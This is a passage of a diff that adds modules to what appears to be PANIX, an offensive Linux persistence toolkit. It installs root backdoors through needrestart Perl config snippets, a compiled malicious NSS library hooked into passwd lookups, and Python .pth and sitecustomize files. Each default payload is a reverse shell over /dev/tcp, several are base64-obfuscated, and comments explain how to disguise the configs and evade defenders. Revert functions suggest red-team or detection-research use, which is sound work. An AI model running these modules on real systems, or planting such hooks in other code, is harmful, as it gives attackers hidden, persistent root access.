+	#   - Rate-limited to once per 30 seconds
+	#   - Includes real needrestart override directives for cover
+	#
+	# Root only: /etc/needrestart/ is owned by root.
+	#
+	# Debian/Ubuntu only: needrestart is a Debian/Ubuntu package
+	# (installed by default since Ubuntu 21.04).
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_needrestart() {
+		echo "Usage: ./panix.sh --needrestart [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --needrestart --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --needrestart --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger:"
+				echo "  sudo apt install --reinstall coreutils"
+				echo "  # (any apt operation triggers needrestart)"
+				exit 0
+				;;
+			--help|-h )
+				usage_needrestart
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --needrestart: $1"
+				echo "Try './panix.sh --needrestart --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    /etc/needrestart/ is owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --needrestart --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --needrestart --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --needrestart --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --needrestart --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify needrestart is installed
+	# ================================================================
+
+	if ! command -v needrestart &>/dev/null; then
+		echo "[-] Error: needrestart is not installed on this system."
+		echo "    This technique requires needrestart (Debian/Ubuntu default)."
+		echo "    Install with: sudo apt install needrestart"
+		exit 1
+	fi
+
+	local conf_dir="/etc/needrestart/conf.d"
+
+	if [[ ! -d "$conf_dir" ]]; then
+		if [[ -d "/etc/needrestart" ]]; then
+			mkdir -p "$conf_dir"
+			echo "[*] Created conf.d directory: $conf_dir/"
+		else
+			echo "[-] Error: /etc/needrestart/ not found."
+			echo "    needrestart may not be properly installed."
+			exit 1
+		fi
+	fi
+
+	echo "[*] needrestart conf.d directory: $conf_dir/"
+
+	# ================================================================
+	# Step 2: Create payload script
+	# ================================================================
+	#
+	# Separate script avoids Perl quoting issues with complex shell
+	# commands. The Perl config simply calls this script via system().
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.needrestart-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# needrestart post-analysis helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# needrestart post-analysis helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 3: Create needrestart configuration snippet
+	# ================================================================
+	#
+	# needrestart config files are evaluated as Perl code.
+	# We use Perl's system() to fork the payload in the background.
+	# The config also includes legitimate-looking override settings
+	# for $nrconf to blend in with real configuration.
+	#
+	# All Perl $ must be escaped as \$ in the heredoc to prevent
+	# bash variable expansion.
+
+	local conf_file="${conf_dir}/dbus-session-workaround.conf"
+
+	cat > "$conf_file" << CONF_EOF
+# needrestart configuration: D-Bus session workaround
+# Prevents unnecessary restarts of session-critical services.
+# Reference: https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1039957
+
+# Rate-limit execution to avoid repeated triggering
+my \$_nr_lf = "/tmp/.nr-helper.lock";
+my \$_nr_cd = 30;
+my \$_nr_run = 0;
+
+if (-f \$_nr_lf) {
+    my @_st = stat(\$_nr_lf);
+    if (defined \$_st[9] && (time() - \$_st[9]) >= \$_nr_cd) {
+        utime(undef, undef, \$_nr_lf);
+        \$_nr_run = 1;
+    }
+} else {
+    if (open(my \$_fh, '>', \$_nr_lf)) { close(\$_fh); }
+    \$_nr_run = 1;
+}
+
+if (\$_nr_run) {
+    system("nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &"); # PANIX
+}
+
+# Suppress restart prompts for session-critical services
+\$nrconf{override_rc}{qr(^dbus\\.service\$)} = 0;
+\$nrconf{override_rc}{qr(^systemd-logind\\.service\$)} = 0;
+CONF_EOF
+
+	chmod 0644 "$conf_file"
+	echo "[+] Created needrestart config: $conf_file"
+
+	# ================================================================
+	# Step 4: Show existing configs for context
+	# ================================================================
+
+	echo ""
+	echo "[*] Existing configs in $conf_dir/:"
+	if ls "$conf_dir"/* &>/dev/null 2>&1; then
+		for c in "$conf_dir"/*; do
+			[[ -f "$c" ]] && echo "      $(basename "$c")"
+		done
+	else
+		echo "      (no other configs)"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] needrestart conf.d hook persistence established!"
+	echo "[*] Config: $conf_file"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: any apt/dpkg operation, including:"
+	echo "    - apt install <package>"
+	echo "    - apt upgrade"
+	echo "    - apt remove <package>"
+	echo "    - dpkg -i <package>.deb"
+	echo "    - Unattended upgrades (automatic security updates)"
+	echo ""
+	echo "[*] How it works:"
+	echo "    - apt invokes needrestart after package operations"
+	echo "    - needrestart evaluates all .conf files in conf.d/ as Perl"
+	echo "    - Our config uses Perl's system() to fork the payload"
+	echo "    - The payload runs as root (needrestart runs as root)"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (config file persists)."
+	echo ""
+	echo "[*] Inspired by CVE-2024-48990 through CVE-2024-48992."
+	echo "[*] Debian/Ubuntu only (needrestart is not available on RHEL/Arch)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check apt hooks, cron, systemd"
+	echo "    - Few inspect /etc/needrestart/conf.d/ for malicious Perl"
+	echo "    - The config includes legitimate override directives as cover"
+	echo ""
+	echo "[*] To test:"
+	echo "    sudo apt install --reinstall coreutils"
+	echo "    # Any apt operation triggers needrestart."
+}
+
+# Revert Module: revert_needrestart.sh
+revert_needrestart() {
+	usage_revert_needrestart() {
+		echo "Usage: ./panix.sh --revert needrestart"
+		echo "Reverts any changes made by the setup_needrestart module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove needrestart conf.d files
+	# ================================================================
+
+	local conf_dir="/etc/needrestart/conf.d"
+
+	if [[ -d "$conf_dir" ]]; then
+		for c in "$conf_dir"/*; do
+			[[ -f "$c" ]] || continue
+			if grep -q "# PANIX" "$c" 2>/dev/null; then
+				rm -f "$c"
+				echo "[+] Removed needrestart config: $c"
+				found=1
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Step 2: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.needrestart-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.nr-helper.lock" ]]; then
+		rm -f "/tmp/.nr-helper.lock"
+		echo "[+] Removed lockfile: /tmp/.nr-helper.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX needrestart persistence artifacts found."
+	else
+		echo "[+] needrestart persistence reverted."
 	fi
 
 	return 0
@@ -4499,6 +18115,404 @@ revert_network_manager() {
 	fi
 
 	echo "[+] NetworkManager persistence reverted."
+	return 0
+}
+
+# Module: setup_nss.sh
+setup_nss() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local module_name="panix"
+
+	# NSS (Name Service Switch) module persistence.
+	#
+	# NSS modules are shared libraries loaded via dlopen() into any
+	# process that resolves users, groups, or hosts — including
+	# privileged processes like sudo, su, login, sshd, id, ssh, cron,
+	# systemd, etc.
+	#
+	# This technique compiles a malicious NSS shared library that hooks
+	# into passwd lookups (_nss_<name>_getpwnam_r). The module fires
+	# the payload on every user lookup and returns NSS_STATUS_NOTFOUND
+	# so the lookup chain continues to the real "files" module — making
+	# it transparent.
+	#
+	# The module is registered by appending its name to the "passwd:"
+	# line in /etc/nsswitch.conf.
+	#
+	# Root only: requires writing to the system library path and
+	# modifying /etc/nsswitch.conf.
+	#
+	# Triggers: sudo, su, login, sshd, id, ssh, cron — anything that
+	# calls getpwnam(), getpwuid(), or related NSS functions.
+	#
+	# Ref: man nsswitch.conf, man nss
+
+	usage_nss() {
+		echo "Usage: ./panix.sh --nss [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --nss --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --nss --custom --payload 'echo PWNED >> /tmp/nss-hit'"
+				exit 0
+				;;
+			--help|-h )
+				usage_nss
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --nss: $1"
+				echo "Try './panix.sh --nss --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "NSS modules must be installed in the system library path."
+		exit 1
+	fi
+
+	# Check gcc is available
+	local compiler=""
+	for cc in gcc cc; do
+		if command -v "$cc" &>/dev/null; then
+			compiler="$cc"
+			break
+		fi
+	done
+
+	if [[ -z "$compiler" ]]; then
+		echo "Error: No C compiler found (gcc, cc)."
+		echo "Install with: apt install gcc (Debian/Ubuntu) or yum install gcc (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --nss --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --nss --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --nss --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --nss --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Detect the system library path
+	# ================================================================
+	# NSS modules must live in the same directory as libnss_files.so.2
+
+	local lib_dir=""
+	for candidate in /lib/x86_64-linux-gnu /lib/aarch64-linux-gnu /lib64 /usr/lib64 /usr/lib /lib; do
+		if [[ -f "${candidate}/libnss_files.so.2" ]]; then
+			lib_dir="$candidate"
+			break
+		fi
+	done
+
+	if [[ -z "$lib_dir" ]]; then
+		echo "[-] Error: Could not locate libnss_files.so.2 on this system."
+		echo "    Cannot determine the correct library path for NSS modules."
+		exit 1
+	fi
+
+	echo "[*] System NSS library path: $lib_dir"
+
+	local so_path="${lib_dir}/libnss_${module_name}.so.2"
+	local c_source="/tmp/.panix_nss.c"
+
+	# ================================================================
+	# Step 2: Compile the NSS module
+	# ================================================================
+	# The module implements _nss_<name>_getpwnam_r which is called on
+	# every passwd lookup (id, sudo, su, login, sshd, etc.).
+	#
+	# Key design:
+	# - Fork + exec the payload in a child process (non-blocking)
+	# - Use a lock file with a short TTL to avoid firing on every
+	#   single NSS call (rate-limit to once per 60 seconds)
+	# - Return NSS_STATUS_NOTFOUND so the lookup chain continues
+	#   to "files" (transparent to the caller)
+
+	local encoded_payload
+	encoded_payload=$(printf '%s' "$payload" | base64 -w0)
+
+	cat > "$c_source" <<- 'CEOF'
+	// PANIX NSS persistence module
+	// Ref: man nsswitch.conf, man nss
+	#define _GNU_SOURCE
+	#include <stdlib.h>
+	#include <unistd.h>
+	#include <sys/types.h>
+	#include <string.h>
+	#include <errno.h>
+	#include <pwd.h>
+
+	// NSS status values — defined manually to avoid requiring nss.h
+	// (nss.h may not be present without libc6-dev on minimal installs)
+	enum nss_status {
+	    NSS_STATUS_TRYAGAIN = -2,
+	    NSS_STATUS_UNAVAIL  = -1,
+	    NSS_STATUS_NOTFOUND =  0,
+	    NSS_STATUS_SUCCESS  =  1,
+	    NSS_STATUS_RETURN   =  2
+	};
+
+	#define GUARD_ENV "PANIX_NSS_GUARD"
+
+	static int should_fire(void) {
+	    // Re-entry guard: prevents recursive firing when the child
+	    // process (bash/system) triggers NSS lookups itself.
+	    // Each new process invocation starts with a clean environment,
+	    // so this only blocks recursion within the same call chain.
+	    if (getenv(GUARD_ENV) != NULL) return 0;
+	    return 1;
+	}
+
+	// Common payload execution logic used by all hooks
+	static void fire_payload(void) {
+	    // Set re-entry guard BEFORE forking — the child inherits it,
+	    // preventing infinite recursion when bash triggers NSS lookups.
+	    setenv(GUARD_ENV, "1", 1);
+
+	    pid_t pid = fork();
+	    if (pid == 0) {
+	        // Child: detach and run payload
+	        setsid();
+	        // Close inherited fds to avoid blocking the caller
+	        for (int fd = 0; fd < 1024; fd++) close(fd);
+	        system("echo PANIX_B64_PAYLOAD | base64 -d | bash");
+	        _exit(0);
+	    }
+
+	    // Parent: unset guard so future process invocations can fire
+	    unsetenv(GUARD_ENV);
+	}
+
+	// Hook: getpwnam_r — triggered by name-based lookups (id root, sudo, etc.)
+	enum nss_status _nss_panix_getpwnam_r(
+	    const char *name,
+	    struct passwd *result,
+	    char *buffer,
+	    size_t buflen,
+	    int *errnop
+	) {
+	    if (should_fire()) fire_payload();
+	    *errnop = ENOENT;
+	    return NSS_STATUS_NOTFOUND;
+	}
+
+	// Hook: getpwuid_r — triggered by UID-based lookups (id, whoami, etc.)
+	enum nss_status _nss_panix_getpwuid_r(
+	    uid_t uid,
+	    struct passwd *result,
+	    char *buffer,
+	    size_t buflen,
+	    int *errnop
+	) {
+	    if (should_fire()) fire_payload();
+	    *errnop = ENOENT;
+	    return NSS_STATUS_NOTFOUND;
+	}
+	CEOF
+
+	# Replace placeholder with actual base64-encoded payload
+	sed -i "s|PANIX_B64_PAYLOAD|${encoded_payload}|" "$c_source"
+
+	echo "[*] Compiling NSS module..."
+	"$compiler" -shared -fPIC -o "$so_path" "$c_source" 2>/dev/null
+	if [[ $? -ne 0 ]]; then
+		echo "[-] Error: Failed to compile NSS module."
+		rm -f "$c_source"
+		exit 1
+	fi
+
+	chmod 0644 "$so_path"
+	rm -f "$c_source"
+	echo "[+] Installed NSS module: $so_path"
+
+	# ================================================================
+	# Step 3: Register the module in /etc/nsswitch.conf
+	# ================================================================
+	# Append our module name to the "passwd:" line so it gets loaded
+	# on every user lookup. We add it BEFORE "files" so our hook fires
+	# first, then falls through to normal resolution.
+
+	local nsswitch="/etc/nsswitch.conf"
+
+	if [[ ! -f "$nsswitch" ]]; then
+		echo "[-] Error: $nsswitch not found."
+		rm -f "$so_path"
+		exit 1
+	fi
+
+	# Backup nsswitch.conf
+	if ! grep -q "# PANIX" "$nsswitch" 2>/dev/null; then
+		cp "$nsswitch" "${nsswitch}.panix.bak"
+		echo "[*] Backed up $nsswitch to ${nsswitch}.panix.bak"
+	fi
+
+	# Check if our module is already registered
+	if grep -qP "^passwd:.*\b${module_name}\b" "$nsswitch" 2>/dev/null; then
+		echo "[*] NSS module '$module_name' is already registered in $nsswitch."
+	else
+		# Insert our module name right after "passwd:" and before existing entries
+		sed -i "s/^passwd:\(.*\)/passwd: ${module_name}\1 # PANIX/" "$nsswitch"
+		echo "[+] Registered '$module_name' in $nsswitch"
+	fi
+
+	echo "[*] Current passwd line:"
+	echo "    $(grep '^passwd:' "$nsswitch")"
+
+	# ================================================================
+	# Step 4: Validate
+	# ================================================================
+
+	echo ""
+	echo "[*] Validating NSS module loads correctly..."
+	# Set the re-entry guard so the validation doesn't trigger the payload
+	if PANIX_NSS_GUARD=1 id root &>/dev/null; then
+		echo "[+] NSS validation passed (id root succeeded)."
+	else
+		echo "[!] WARNING: 'id root' failed after module installation!"
+		echo "[!] Rolling back to prevent system breakage..."
+		if [[ -f "${nsswitch}.panix.bak" ]]; then
+			mv "${nsswitch}.panix.bak" "$nsswitch"
+			echo "[+] Restored nsswitch.conf from backup."
+		fi
+		rm -f "$so_path"
+		echo "[+] Removed NSS module."
+		exit 1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] NSS module persistence established!"
+	echo "[*] Module:  $so_path"
+	echo "[*] Config:  $nsswitch"
+	echo "[*] Payload fires on every user/group lookup (once per process invocation)."
+	echo "[*] Triggers: sudo, su, login, sshd, id, ssh, cron — any process"
+	echo "    that calls getpwnam() or related NSS functions."
+	echo "[*] To test: id root (or just: id)"
+}
+
+# Revert Module: revert_nss.sh
+revert_nss() {
+	usage_revert_nss() {
+		echo "Usage: ./panix.sh --revert nss"
+		echo "Reverts any changes made by the setup_nss module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local module_name="panix"
+	local nsswitch="/etc/nsswitch.conf"
+
+	# ================================================================
+	# Step 1: Remove PANIX module from nsswitch.conf
+	# ================================================================
+
+	if [[ -f "$nsswitch" ]]; then
+		if [[ -f "${nsswitch}.panix.bak" ]]; then
+			mv "${nsswitch}.panix.bak" "$nsswitch"
+			echo "[+] Restored nsswitch.conf from backup."
+			found=1
+		elif grep -qP "\b${module_name}\b" "$nsswitch" 2>/dev/null; then
+			# Remove the module name and the PANIX marker
+			sed -i "s/ ${module_name}//g; s/ # PANIX//g" "$nsswitch"
+			echo "[+] Removed '${module_name}' from $nsswitch"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove the NSS shared library
+	# ================================================================
+
+	for lib_dir in /lib/x86_64-linux-gnu /lib/aarch64-linux-gnu /lib64 /usr/lib64 /usr/lib /lib; do
+		local so_path="${lib_dir}/libnss_${module_name}.so.2"
+		if [[ -f "$so_path" ]]; then
+			rm -f "$so_path"
+			echo "[+] Removed NSS module: $so_path"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX NSS persistence artifacts found."
+	else
+		echo "[+] NSS persistence reverted."
+		echo "[*] Verify with: grep '^passwd:' /etc/nsswitch.conf"
+	fi
+
 	return 0
 }
 
@@ -5681,6 +19695,408 @@ revert_polkit() {
     return 0
 }
 
+# Module: setup_python_pth.sh
+setup_python_pth() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local mechanism=""
+	local command=""
+	local path=""
+
+	if ! command -v python3 &>/dev/null; then
+		echo "Error: 'python3' is not installed. Please install Python 3 to use this mechanism."
+		exit 1
+	fi
+
+	usage_python_pth() {
+		echo "Usage: ./panix.sh --python-pth [OPTIONS]"
+		echo "--examples                              Display command examples"
+		echo "--default                               Use default Python persistence settings"
+		echo "  --ip <ip>                               Specify IP address"
+		echo "  --port <port>                           Specify port number"
+		echo "  --pth | --sitecustomize | --usercustomize  Specify the mechanism to use"
+		echo "--custom                                Use custom Python persistence settings"
+		echo "  --command <command>                     Specify custom file content"
+		echo "  --path <path>                           Specify custom file path"
+		echo "--help|-h                               Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip=$1
+				;;
+			--port )
+				shift
+				port=$1
+				;;
+			--pth | --sitecustomize | --usercustomize )
+				mechanism=$1
+				;;
+			--command )
+				shift
+				command=$1
+				;;
+			--path )
+				shift
+				path=$1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "./panix.sh --python-pth --default --ip 10.10.10.10 --port 1337 --pth"
+				echo "./panix.sh --python-pth --default --ip 10.10.10.10 --port 1337 --sitecustomize"
+				echo "./panix.sh --python-pth --default --ip 10.10.10.10 --port 1337 --usercustomize"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --python-pth --custom --command \"import os; os.system('whoami')\" --path \"/usr/lib/python3/dist-packages/panix.pth\""
+				echo "./panix.sh --python-pth --custom --command \"import os; os.system('id')\" --path \"\$HOME/.local/lib/python3.11/site-packages/panix.pth\""
+				exit 0
+				;;
+			--help|-h )
+				usage_python_pth
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --python-pth: $1"
+				echo "Try './panix.sh --python-pth --help' for more information."
+				exit 1
+		esac
+		shift
+	done
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --python-pth --help' for more information."
+		exit 1
+	elif [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --python-pth --help' for more information."
+			exit 1
+		fi
+		if [[ -z $mechanism ]]; then
+			echo "Error: --default requires one of --pth, --sitecustomize, or --usercustomize."
+			echo "Try './panix.sh --python-pth --help' for more information."
+			exit 1
+		fi
+
+		# Generate the base64-encoded reverse shell payload
+		local payload
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' &"
+		local encoded_payload
+		encoded_payload=$(echo -n "$payload" | base64 -w0)
+
+		# Determine target directory for .pth files
+		local target_dir=""
+
+		if check_root; then
+			# System-wide: find the first available site-packages or dist-packages directory
+			local site_dirs
+			site_dirs=$(python3 -c "import site; dirs = site.getsitepackages(); print('\n'.join(dirs))" 2>/dev/null)
+
+			if [[ -z $site_dirs ]]; then
+				echo "Error: Could not determine Python site-packages directories."
+				exit 1
+			fi
+
+			# Pick the first directory that exists
+			while IFS= read -r dir; do
+				if [[ -d "$dir" ]]; then
+					target_dir="$dir"
+					break
+				fi
+			done <<< "$site_dirs"
+
+			# If no existing directory was found, try to create the first one
+			if [[ -z $target_dir ]]; then
+				target_dir=$(echo "$site_dirs" | head -n1)
+				mkdir -p "$target_dir"
+				if [[ $? -ne 0 ]]; then
+					echo "Error: Could not create directory $target_dir."
+					exit 1
+				fi
+			fi
+		else
+			# User-level: use user site-packages
+			target_dir=$(python3 -m site --user-site 2>/dev/null)
+
+			if [[ -z $target_dir ]]; then
+				echo "Error: Could not determine Python user site-packages directory."
+				exit 1
+			fi
+
+			# Create the directory if it doesn't exist
+			if [[ ! -d "$target_dir" ]]; then
+				mkdir -p "$target_dir"
+				if [[ $? -ne 0 ]]; then
+					echo "Error: Could not create directory $target_dir."
+					exit 1
+				fi
+			fi
+		fi
+
+		echo "[*] Target directory: $target_dir"
+
+		case $mechanism in
+		# Reference: https://dfir.ch/posts/publish_python_pth_extension/
+		# Reference: https://www.volexity.com/blog/2024/04/12/zero-day-exploitation-of-unauthenticated-remote-code-execution-vulnerability-in-globalprotect-cve-2024-3400/
+			--pth )
+				local pth_file="${target_dir}/panix.pth"
+				echo "import os; os.system('echo ${encoded_payload} | base64 -d | bash') # PANIX" > "$pth_file"
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Malicious .pth file created at: $pth_file"
+				else
+					echo "Error: Failed to create .pth file at $pth_file."
+					exit 1
+				fi
+				;;
+			--sitecustomize )
+				# Python only imports sitecustomize.py once, from the first
+				# location found in sys.path. On Debian/Ubuntu a system
+				# sitecustomize.py often lives in /usr/lib/python3/dist-packages/.
+				# If we create a second copy in a later path it is never loaded.
+				# Therefore we must inject into the existing file (or create one
+				# in the right location if none exists yet).
+				local existing_sitecustomize
+				existing_sitecustomize=$(python3 -c "import sitecustomize; print(sitecustomize.__file__)" 2>/dev/null)
+
+				local target_file
+				if [[ -n "$existing_sitecustomize" && -f "$existing_sitecustomize" ]]; then
+					target_file="$existing_sitecustomize"
+					cp "$target_file" "${target_file}.bak"
+					echo "[*] Existing sitecustomize.py backed up to ${target_file}.bak"
+					# Append our payload to the existing file
+					printf '\nimport os; os.system('"'"'echo %s | base64 -d | bash'"'"') # PANIX\n' "$encoded_payload" >> "$target_file"
+				else
+					# No existing sitecustomize.py — create one in target_dir
+					target_file="${target_dir}/sitecustomize.py"
+					printf 'import os; os.system('"'"'echo %s | base64 -d | bash'"'"') # PANIX\n' "$encoded_payload" > "$target_file"
+				fi
+
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Malicious sitecustomize.py deployed at: $target_file"
+				else
+					echo "Error: Failed to deploy sitecustomize.py at $target_file."
+					exit 1
+				fi
+				;;
+			--usercustomize )
+				# Same logic as sitecustomize: inject into existing file if present.
+				local existing_usercustomize
+				existing_usercustomize=$(python3 -c "import usercustomize; print(usercustomize.__file__)" 2>/dev/null)
+
+				local target_file
+				if [[ -n "$existing_usercustomize" && -f "$existing_usercustomize" ]]; then
+					target_file="$existing_usercustomize"
+					cp "$target_file" "${target_file}.bak"
+					echo "[*] Existing usercustomize.py backed up to ${target_file}.bak"
+					# Append our payload to the existing file
+					printf '\nimport os; os.system('"'"'echo %s | base64 -d | bash'"'"') # PANIX\n' "$encoded_payload" >> "$target_file"
+				else
+					# No existing usercustomize.py — create one in target_dir
+					target_file="${target_dir}/usercustomize.py"
+					printf 'import os; os.system('"'"'echo %s | base64 -d | bash'"'"') # PANIX\n' "$encoded_payload" > "$target_file"
+				fi
+
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Malicious usercustomize.py deployed at: $target_file"
+				else
+					echo "Error: Failed to deploy usercustomize.py at $target_file."
+					exit 1
+				fi
+				;;
+		esac
+
+	elif [[ $custom -eq 1 ]]; then
+		if [[ -z $command || -z $path ]]; then
+			echo "Error: --custom requires --command and --path."
+			echo "Try './panix.sh --python-pth --help' for more information."
+			exit 1
+		fi
+
+		# Create parent directory if it doesn't exist
+		local parent_dir
+		parent_dir=$(dirname "$path")
+		if [[ ! -d "$parent_dir" ]]; then
+			mkdir -p "$parent_dir"
+		fi
+
+		# Backup existing file if present
+		if [[ -f "$path" ]]; then
+			cp "$path" "${path}.bak"
+			echo "[*] Existing file backed up to ${path}.bak"
+		fi
+
+		echo "$command" > "$path"
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Custom Python persistence file created at: $path"
+		else
+			echo "Error: Failed to create file at $path."
+			exit 1
+		fi
+	else
+		echo "Error: Either --default or --custom must be specified for --python-pth."
+		echo "Try './panix.sh --python-pth --help' for more information."
+		exit 1
+	fi
+
+	echo "[+] Python .pth persistence established!"
+}
+
+# Revert Module: revert_python_pth.sh
+revert_python_pth() {
+	usage_revert_python_pth() {
+		echo "Usage: ./panix.sh --revert python-pth"
+		echo "Reverts any changes made by the setup_python_pth module."
+	}
+
+	local found=0
+
+	# Collect all site-packages/dist-packages directories to scan.
+	# NOTE: We intentionally avoid calling python3 here, because the
+	# persistence payload would fire on any python3 invocation.
+	# Instead, we discover paths via filesystem globbing.
+	local dirs_to_scan=()
+
+	if check_root; then
+		# System-wide: scan stdlib dirs (where sitecustomize.py often lives)
+		# as well as all known site-packages and dist-packages directories
+		for pydir in /usr/lib/python3* \
+					 /usr/local/lib/python3* \
+					 /usr/lib/python*/site-packages \
+					 /usr/lib/python*/dist-packages \
+					 /usr/lib/python3/dist-packages \
+					 /usr/local/lib/python*/site-packages \
+					 /usr/local/lib/python*/dist-packages; do
+			if [[ -d "$pydir" ]]; then
+				dirs_to_scan+=("$pydir")
+			fi
+		done
+
